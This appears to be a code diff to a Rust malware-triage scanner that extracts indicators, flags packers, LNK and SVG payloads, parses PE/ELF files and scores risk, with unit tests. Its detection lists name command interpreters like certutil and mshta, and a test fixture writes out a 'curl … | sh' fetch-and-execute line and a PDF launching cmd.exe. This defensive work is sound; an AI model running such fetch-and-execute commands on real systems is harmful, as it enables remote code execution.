+        for m in RE_BASE64.find_iter(slice) {
+            let bytes = m.as_bytes();
+            if is_likely_base64(bytes) {
+                let preview = String::from_utf8_lossy(&bytes[..32]);
+                let val = format!("{}…[{}b]", preview, bytes.len());
+                if !seen.insert((3, val.clone())) {
+                    continue;
+                }
+                let ctx = String::from_utf8_lossy(&bytes[..bytes.len().min(128)]).into_owned();
+                results.push(IocEntry {
+                    kind: IocKind::Base64Blob,
+                    value: val,
+                    context: Some(ctx),
+                    offset: Some((base + m.start()) as u64),
+                    severity: if is_script { Severity::High } else { Severity::Low },
+                });
+                b64_count += 1;
+                if b64_count >= MAX_IOC_PER_KIND {
+                    break 'b64;
+                }
+            }
+        }
+    }
+
+    // Dangerous API/command patterns — single-pass RegexSet DFA!
+    for &(base, slice) in &slices {
+        let matches = RE_DANGEROUS_SET.matches(slice);
+        for idx in matches.into_iter() {
+            let (pattern, severity) = &DANGEROUS_PATTERNS[idx];
+            if !seen.insert((4, (*pattern).to_string())) {
+                continue;
+            }
+            let pat_bytes = pattern.as_bytes();
+            let pos = slice
+                .windows(pat_bytes.len())
+                .position(|w| w == pat_bytes)
+                .unwrap_or(0);
             let start = pos.saturating_sub(20);
-            let end = (pos + pattern.len() + 40).min(text.len());
-            let context = text[start..end].replace('\n', " ").replace('\r', "");
+            let end = (pos + pat_bytes.len() + 40).min(slice.len());
+            let context = String::from_utf8_lossy(&slice[start..end])
+                .replace('\n', " ")
+                .replace('\r', "");
             results.push(IocEntry {
                 kind: IocKind::DangerousCall,
-                value: pattern.to_string(),
+                value: (*pattern).to_string(),
                 context: Some(context),
-                offset: Some(pos as u64),
+                offset: Some((base + pos) as u64),
                 severity: severity.clone(),
             });
         }
     }
 
-    // Deduplicate by value
-    results.sort_by(|a, b| a.value.cmp(&b.value));
-    results.dedup_by(|a, b| a.value == b.value && a.kind == b.kind);
     results
 }
 
@@ -488,7 +937,10 @@ pub fn check_polyglot(data: &[u8], kind: &FileKind) -> PolyglotResult {
 
     // Check archive contents
     let (archive_contents, suspicious_archive_entries) = match kind {
-        FileKind::Zip | FileKind::Deb | FileKind::AppImage | FileKind::MsOfficeNew
+        FileKind::Zip
+        | FileKind::Jar
+        | FileKind::Apk
+        | FileKind::MsOfficeNew
         | FileKind::Odt => inspect_zip_contents(data),
         _ => (Vec::new(), Vec::new()),
     };
@@ -587,9 +1039,11 @@ fn inspect_zip_contents(data: &[u8]) -> (Vec<ArchiveEntry>, Vec<String>) {
 pub fn check_macros(data: &[u8], kind: &FileKind) -> MacroResult {
     match kind {
         FileKind::Pdf => check_pdf_actions(data),
-        FileKind::MsOfficeOld => check_ole_macros(data),
+        FileKind::MsOfficeOld | FileKind::Msi => check_ole_macros(data),
         FileKind::MsOfficeNew => check_ooxml_macros(data),
         FileKind::Rtf => check_rtf_macros(data),
+        FileKind::Svg | FileKind::Html => check_web_script_payloads(data),
+        FileKind::Lnk => check_lnk_payloads(data),
         _ => MacroResult {
             has_macros: false,
             macro_indicators: Vec::new(),
@@ -601,6 +1055,111 @@ pub fn check_macros(data: &[u8], kind: &FileKind) -> MacroResult {
             has_open_action: false,
         },
     }
+}
+
+fn check_web_script_payloads(data: &[u8]) -> MacroResult {
+    let text = String::from_utf8_lossy(&data[..data.len().min(2 * 1024 * 1024)]).to_lowercase();
+    let mut indicators = Vec::new();
+    let mut has_js = false;
+
+    for kw in &["<script", "javascript:", "onload=", "onerror=", "onclick=", "<foreignobject", "eval(", "document.cookie"] {
+        if text.contains(kw) {
+            indicators.push(kw.to_string());
+            if *kw == "<script" || *kw == "javascript:" || *kw == "onload=" || *kw == "onerror=" {
+                has_js = true;
+            }
+        }
+    }
+
+    let external_links: Vec<String> = RE_URL
+        .find_iter(&data[..data.len().min(2 * 1024 * 1024)])
+        .take(50)
+        .map(|m| String::from_utf8_lossy(m.as_bytes()).into_owned())
+        .collect();
+
+    MacroResult {
+        has_macros: has_js,
+        macro_indicators: indicators.clone(),
+        has_external_links: !external_links.is_empty(),
+        external_links,
+        pdf_actions: indicators,
+        has_javascript: has_js,
+        has_launch_action: false,
+        has_open_action: false,
+    }
+}
+
+fn check_lnk_payloads(data: &[u8]) -> MacroResult {
+    let text = String::from_utf8_lossy(&data[..data.len().min(512 * 1024)]).to_lowercase();
+    let mut indicators = Vec::new();
+    let mut has_launch = false;
+
+    for kw in &["powershell", "cmd.exe", "mshta", "wscript", "cscript", "rundll32", "certutil", "bitsadmin"] {
+        if text.contains(kw) {
+            indicators.push(kw.to_string());
+            has_launch = true;
+        }
+    }
+
+    MacroResult {
+        has_macros: has_launch,
+        macro_indicators: indicators.clone(),
+        has_external_links: false,
+        external_links: Vec::new(),
+        pdf_actions: indicators,
+        has_javascript: false,
+        has_launch_action: has_launch,
+        has_open_action: false,
+    }
+}
+
+pub fn compute_byte_histogram(data: &[u8]) -> Vec<u64> {
+    // 16 buckets covering 0x00..0xFF (each bucket = 16 byte values)
+    let mut buckets = vec![0u64; 16];
+    let step = (data.len() / 2_000_000).max(1);
+    for &b in data.iter().step_by(step) {
+        buckets[(b >> 4) as usize] += 1;
+    }
+    buckets
+}
+
+pub fn collect_format_notes(
+    magic: &MagicResult,
+    pe_info: Option<&PeInfo>,
+    elf_info: Option<&ElfInfo>,
+    polyglot: &PolyglotResult,
+    macros: &MacroResult,
+) -> Vec<String> {
+    let mut notes = Vec::new();
+    if let Some(pe) = pe_info {
+        for sec in &pe.sections {
+            let n = sec.name.to_uppercase();
+            if n.contains("UPX") || n.contains("ASPACK") || n.contains("THEMIDA") || n.contains("VMP") {
+                notes.push(format!("Packer section detected: {}", sec.name));
+            }
+        }
+        if !pe.has_signature {
+            notes.push("PE binary is not Authenticode-signed".to_string());
+        }
+    }
+    if let Some(elf) = elf_info {
+        if !elf.has_nx {
+            notes.push("ELF missing NX (Non-Executable stack) marker".to_string());
+        }
+        if !elf.has_pie {
+            notes.push("ELF compiled without PIE (ASLR)".to_string());
+        }
+    }
+    if magic.detected_kind == FileKind::Svg && macros.has_javascript {
+        notes.push("SVG contains active script / XSS vector".to_string());
+    }
+    if magic.detected_kind == FileKind::Lnk && macros.has_launch_action {
+        notes.push("Windows LNK shortcut invokes command interpreter".to_string());
+    }
+    if polyglot.trailing_data_detected {
+        notes.push(format!("Appended trailing payload: {} bytes", polyglot.trailing_bytes));
+    }
+    notes
 }
 
 fn check_pdf_actions(data: &[u8]) -> MacroResult {
@@ -627,8 +1186,9 @@ fn check_pdf_actions(data: &[u8]) -> MacroResult {
 
     // External URLs in PDF
     let external_links: Vec<String> = RE_URL
-        .find_iter(&text)
-        .map(|m| m.as_str().to_string())
+        .find_iter(data)
+        .take(100)
+        .map(|m| String::from_utf8_lossy(m.as_bytes()).into_owned())
         .collect();
 
     MacroResult {
@@ -686,9 +1246,8 @@ fn check_ooxml_macros(data: &[u8]) -> MacroResult {
                 if name.contains("externallinks") || name.contains("external") {
                     let mut content = Vec::new();
                     let _ = file.read_to_end(&mut content);
-                    let text = String::from_utf8_lossy(&content);
-                    for m in RE_URL.find_iter(&text) {
-                        external_links.push(m.as_str().to_string());
+                    for m in RE_URL.find_iter(&content).take(100) {
+                        external_links.push(String::from_utf8_lossy(m.as_bytes()).into_owned());
                     }
                 }
             }
@@ -880,13 +1439,15 @@ fn parse_elf_sections(data: &[u8], is_64bit: bool, is_le: bool) -> Vec<ElfSectio
 
 fn extract_elf_dynamic_libs(data: &[u8]) -> Vec<String> {
     let mut libs = Vec::new();
-    // Look for .so library names
-    let re_so = Regex::new(r"lib[a-zA-Z0-9_\-]+\.so(?:\.\d+)*").unwrap();
-    let text = String::from_utf8_lossy(data);
-    for m in re_so.find_iter(&text) {
-        let lib = m.as_str().to_string();
-        if !libs.contains(&lib) {
+    let mut seen = HashSet::new();
+    let scan_slice = &data[..data.len().min(MAX_IOC_HEAD_BYTES)];
+    for m in RE_SO_LIB.find_iter(scan_slice) {
+        let lib = String::from_utf8_lossy(m.as_bytes()).into_owned();
+        if seen.insert(lib.clone()) {
             libs.push(lib);
+            if libs.len() >= 128 {
+                break;
+            }
         }
     }
     libs
@@ -951,8 +1512,15 @@ pub fn parse_pe(data: &[u8]) -> Option<PeInfo> {
     // Parse sections
     let sections = parse_pe_sections(data, pe_offset);
 
-    // Check signature (Authenticode - look for PKCS#7)
-    let has_signature = data.windows(4).any(|w| w == b"0\x82" || w == b"\x30\x82");
+    // Check Authenticode signature via PE Optional Header Security DataDirectory[4] (O(1))
+    let sec_dir_offset = pe_offset + 24 + if is_pe32plus { 144 } else { 128 };
+    let has_signature = if sec_dir_offset + 8 <= data.len() {
+        let sec_va = u32::from_le_bytes(data[sec_dir_offset..sec_dir_offset + 4].try_into().unwrap_or([0u8; 4]));
+        let sec_size = u32::from_le_bytes(data[sec_dir_offset + 4..sec_dir_offset + 8].try_into().unwrap_or([0u8; 4]));
+        sec_va > 0 && sec_size > 0
+    } else {
+        false
+    };
 
     Some(PeInfo {
         arch,
@@ -966,15 +1534,17 @@ pub fn parse_pe(data: &[u8]) -> Option<PeInfo> {
     })
 }
 
-fn extract_pe_imports(data: &[u8], pe_offset: usize, is_pe32plus: bool) -> Vec<String> {
-    // Simple string scan for DLL names
+fn extract_pe_imports(data: &[u8], _pe_offset: usize, _is_pe32plus: bool) -> Vec<String> {
     let mut imports = Vec::new();
-    let re_dll = Regex::new(r"[A-Z][a-zA-Z0-9_]+\.dll").unwrap();
-    let text = String::from_utf8_lossy(data);
-    for m in re_dll.find_iter(&text) {
-        let dll = m.as_str().to_string();
-        if !imports.contains(&dll) {
+    let mut seen = HashSet::new();
+    let scan_slice = &data[..data.len().min(MAX_IOC_HEAD_BYTES)];
+    for m in RE_DLL_NAME.find_iter(scan_slice) {
+        let dll = String::from_utf8_lossy(m.as_bytes()).into_owned();
+        if seen.insert(dll.to_lowercase()) {
             imports.push(dll);
+            if imports.len() >= 128 {
+                break;
+            }
         }
     }
     imports
@@ -1026,43 +1596,47 @@ fn parse_pe_sections(data: &[u8], pe_offset: usize) -> Vec<PeSection> {
     sections
 }
 
-// ─── String extraction ────────────────────────────────────────────────────────
+// ─── String extraction (zero-copy scan with IPC cap) ──────────────────────────
 
 pub fn extract_strings(data: &[u8], min_len: usize) -> Vec<StringEntry> {
-    let mut strings = Vec::new();
-    let mut current_start = 0usize;
-    let mut current = Vec::new();
+    let mut strings = Vec::with_capacity(MAX_STRINGS_COUNT.min(512));
+    let scan_slice = &data[..data.len().min(MAX_STRINGS_HEAD_BYTES)];
+    let mut start: Option<usize> = None;
 
-    for (i, &b) in data.iter().enumerate() {
+    for (i, &b) in scan_slice.iter().enumerate() {
         if b.is_ascii_graphic() || b == b' ' || b == b'\t' {
-            if current.is_empty() {
-                current_start = i;
+            if start.is_none() {
+                start = Some(i);
             }
-            current.push(b);
-        } else {
-            if current.len() >= min_len {
-                if let Ok(s) = std::str::from_utf8(&current) {
+        } else if let Some(s_idx) = start.take() {
+            let len = i - s_idx;
+            if len >= min_len {
+                if let Ok(s) = std::str::from_utf8(&scan_slice[s_idx..i]) {
                     strings.push(StringEntry {
-                        value: s.to_string(),
-                        offset: current_start as u64,
+                        value: s[..s.len().min(256)].to_string(),
+                        offset: s_idx as u64,
                         encoding: "ASCII".to_string(),
-                        length: s.len(),
+                        length: len,
                     });
+                    if strings.len() >= MAX_STRINGS_COUNT {
+                        return strings;
+                    }
                 }
             }
-            current.clear();
         }
     }
 
-    // Last string
-    if current.len() >= min_len {
-        if let Ok(s) = std::str::from_utf8(&current) {
-            strings.push(StringEntry {
-                value: s.to_string(),
-                offset: current_start as u64,
-                encoding: "ASCII".to_string(),
-                length: s.len(),
-            });
+    if let Some(s_idx) = start {
+        let len = scan_slice.len() - s_idx;
+        if len >= min_len && strings.len() < MAX_STRINGS_COUNT {
+            if let Ok(s) = std::str::from_utf8(&scan_slice[s_idx..]) {
+                strings.push(StringEntry {
+                    value: s[..s.len().min(256)].to_string(),
+                    offset: s_idx as u64,
+                    encoding: "ASCII".to_string(),
+                    length: len,
+                });
+            }
         }
     }
 
@@ -1077,6 +1651,7 @@ pub fn compute_risk(
     iocs: &[IocEntry],
     polyglot: &PolyglotResult,
     macros: &MacroResult,
+    pe_info: Option<&PeInfo>,
 ) -> RiskScore {
     let mut factors: Vec<RiskFactor> = Vec::new();
     let mut total: u32 = 0;
@@ -1144,27 +1719,35 @@ pub fn compute_risk(
         total += 20;
     }
 
-    // High entropy (packed/obfuscated)
-    if entropy.is_encrypted {
-        factors.push(RiskFactor {
-            description: format!(
-                "Very high entropy ({:.2}) — likely encrypted or strongly obfuscated",
-                entropy.overall
-            ),
-            weight: 15,
-            severity: Severity::High,
-        });
-        total += 15;
-    } else if entropy.is_packed {
-        factors.push(RiskFactor {
-            description: format!(
-                "High entropy ({:.2}) — likely packed or compressed",
-                entropy.overall
-            ),
-            weight: 8,
-            severity: Severity::Medium,
-        });
-        total += 8;
+    // High entropy (packed/obfuscated) — skip inherently compressed formats (.deb, .zip, .png, etc.)
+    // For PE installers (NSIS/Inno/Electron Setup), the overlay archive has ~8.0 entropy while `.text` is normal (< 7.2).
+    let pe_has_normal_code_section = pe_info
+        .and_then(|pe| pe.sections.iter().find(|s| s.name == ".text" || s.name == "CODE"))
+        .map(|s| s.entropy < 7.2)
+        .unwrap_or(false);
+
+    if !is_inherently_compressed(&magic.detected_kind) && !pe_has_normal_code_section {
+        if entropy.is_encrypted {
+            factors.push(RiskFactor {
+                description: format!(
+                    "Very high entropy ({:.2}) — likely encrypted or strongly obfuscated",
+                    entropy.overall
+                ),
+                weight: 15,
+                severity: Severity::High,
+            });
+            total += 15;
+        } else if entropy.is_packed {
+            factors.push(RiskFactor {
+                description: format!(
+                    "High entropy ({:.2}) — likely packed or compressed",
+                    entropy.overall
+                ),
+                weight: 8,
+                severity: Severity::Medium,
+            });
+            total += 8;
+        }
     }
 
     // IOC severity
@@ -1205,3 +1788,113 @@ pub fn compute_risk(
         factors,
     }
 }
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn test_magic_spoofing_detection() {
+        let mut fake_jpg = b"\x7fELF\x02\x01\x01\x00".to_vec();
+        fake_jpg.resize(64, 0);
+        let res = detect_file_kind(&fake_jpg, "jpg");
+        assert_eq!(res.detected_kind, FileKind::Elf);
+        assert!(res.mismatch);
+    }
+
+    #[test]
+    fn test_deb_and_appimage_detection() {
+        let deb = b"!<arch>\ndebian-binary   1234567890  0     0     100644  4         `\n2.0\n";
+        assert_eq!(detect_file_kind(deb, "deb").detected_kind, FileKind::Deb);
+
+        let mut appimage = vec![0u8; 64];
+        appimage[0..4].copy_from_slice(b"\x7fELF");
+        appimage[8..11].copy_from_slice(b"AI\x02");
+        assert_eq!(detect_file_kind(&appimage, "AppImage").detected_kind, FileKind::AppImage);
+    }
+
+    #[test]
+    fn test_polyglot_jpeg_trailing_elf() {
+        let mut data = vec![0xFF, 0xD8, 0xFF, 0xE0, 0x00, 0x10, 0xFF, 0xD9];
+        data.extend_from_slice(b"\x7fELF");
+        data.resize(data.len() + 128, 0x41);
+        let poly = check_polyglot(&data, &FileKind::Jpeg);
+        assert!(poly.trailing_data_detected);
+        assert_eq!(poly.trailing_kind, Some(FileKind::Elf));
+    }
+
+    #[test]
+    fn test_pdf_macro_actions() {
+        let pdf = b"%PDF-1.7\n1 0 obj << /OpenAction << /S /JavaScript /JS (app.alert(1)) >> /Launch (cmd.exe) >> endobj";
+        let m = check_macros(pdf, &FileKind::Pdf);
+        assert!(m.has_macros);
+        assert!(m.has_javascript);
+        assert!(m.has_launch_action);
+        assert!(m.has_open_action);
+    }
+
+    #[test]
+    fn test_entropy_and_iocs_and_risk() {
+        let script = b"#!/bin/bash\ncurl http://185.220.101.1/payload.sh | sh\neval $(echo aGVsbG8= | base64 -d)\n";
+        let magic = detect_file_kind(script, "sh");
+        let entropy = compute_entropy(script);
+        let iocs = extract_iocs(script, &magic.detected_kind);
+        let poly = check_polyglot(script, &magic.detected_kind);
+        let macros = check_macros(script, &magic.detected_kind);
+        let risk = compute_risk(&magic, &entropy, &iocs, &poly, &macros, None);
+
+        assert_eq!(magic.detected_kind, FileKind::ShellScript);
+        assert!(entropy.overall > 3.0 && entropy.overall < 7.0);
+        assert!(iocs.iter().any(|i| i.kind == IocKind::Ipv4 && i.value == "185.220.101.1"));
+        assert!(iocs.iter().any(|i| i.kind == IocKind::DangerousCall));
+        assert!(risk.score > 0 && risk.score <= 100);
+    }
+
+    #[test]
+    fn test_large_pe_167mb_speed() {
+        let mut data = vec![0x41u8; 167 * 1024 * 1024];
+        data[0..2].copy_from_slice(b"MZ");
+        data[60..64].copy_from_slice(&64u32.to_le_bytes());
+        data[64..68].copy_from_slice(b"PE\0\0");
+        data[68..70].copy_from_slice(&0x8664u16.to_le_bytes());
+        data[88..90].copy_from_slice(&0x20Bu16.to_le_bytes());
+        let sample = b"KERNEL32.dll\0VirtualAlloc\0https://example.org/test\0185.10.20.30\0";
+        data[512..512 + sample.len()].copy_from_slice(sample);
+
+        let start = std::time::Instant::now();
+        let magic = detect_file_kind(&data, "exe");
+        let ((hashes, entropy), ((iocs, strings), pe_info)) = rayon::join(
+            || rayon::join(|| compute_hashes(&data), || compute_entropy(&data)),
+            || rayon::join(|| rayon::join(|| extract_iocs(&data, &magic.detected_kind), || extract_strings(&data, 6)), || parse_pe(&data)),
+        );
+        let elapsed_ms = start.elapsed().as_millis();
+        eprintln!("167MB PE analyzed in {} ms (hashes={}, blocks={}, iocs={}, strings={}, pe={})",
+            elapsed_ms, hashes.sha256.len(), entropy.blocks.len(), iocs.len(), strings.len(), pe_info.is_some());
+        assert_eq!(magic.detected_kind, FileKind::Pe);
+        assert!(entropy.blocks.len() <= 260);
+        assert!(elapsed_ms < 15_000, "167MB PE took too long: {}ms", elapsed_ms);
+    }
+
+    #[test]
+    fn test_clean_deb_no_false_positives() {
+        let mut deb = b"!<arch>\ndebian-binary   1234567890  0     0     100644  4         `\n2.0\n".to_vec();
+        // Append high-entropy compressed-looking payload + repetitive ASCII table
+        for i in 0..4096u32 {
+            deb.push(((i * 73 + 19) % 256) as u8);
+        }
+        deb.extend_from_slice(b"AAAABBBBCCCCDDDDEEEEFFFFGGGGHHHHIIIIJJJJKKKKLLLLMMMMNNNNOOOOPPPPQQQQRRRR");
+        let magic = detect_file_kind(&deb, "deb");
+        let entropy = compute_entropy(&deb);
+        let iocs = extract_iocs(&deb, &magic.detected_kind);
+        let poly = check_polyglot(&deb, &magic.detected_kind);
+        let macros = check_macros(&deb, &magic.detected_kind);
+        let risk = compute_risk(&magic, &entropy, &iocs, &poly, &macros, None);
+
+        assert_eq!(magic.detected_kind, FileKind::Deb);
+        assert_eq!(risk.score, 0);
+        assert_eq!(risk.level, "CLEAN");
+        assert!(!is_likely_base64(b"AAAABBBBCCCCDDDDEEEEFFFFGGGGHHHHIIIIJJJJKKKKLLLLMMMMNNNNOOOOPPPPQQQQRRRR"));
+        assert!(!is_likely_base64(b"imgCHConfigAppBuffersPotassiumVeryLongCamelCaseSymbolNameIdentifierXYZ"));
+    }
+}
+
